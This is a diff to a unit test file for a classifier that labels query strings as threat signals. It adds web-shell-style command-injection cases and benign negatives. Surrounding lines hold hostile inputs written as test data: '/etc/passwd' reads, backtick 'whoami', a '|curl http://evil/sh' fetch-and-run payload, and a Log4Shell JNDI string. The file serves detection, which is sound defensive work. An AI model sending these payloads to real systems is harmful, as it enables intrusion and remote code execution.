@@ -38,6 +38,11 @@ public class ThreatSignalsClassifierTests
     // ---- Command injection ----
     [InlineData("?host=127.0.0.1;cat+/etc/passwd", "Command injection")]
     [InlineData("?x=`whoami`", "Command injection")]
+    [InlineData("a=1&cmd=whoami", "Command injection")]                            // a web shell
+    [InlineData("?cmd=cat+/etc/hosts", "Command injection")]
+    [InlineData("?x=1&id", "Command injection")]
+    [InlineData("page=2&id=7", null)]                                              // a parameter's name isn't a command
+    [InlineData("?m=12&cat=3&cmd=list", null)]
     [InlineData("?cmd=|curl http://evil/sh", "Command injection")]
     // ---- Code injection / RCE ----
     [InlineData("?x=${jndi:ldap://evil/a}", "Code injection")]                     // Log4Shell
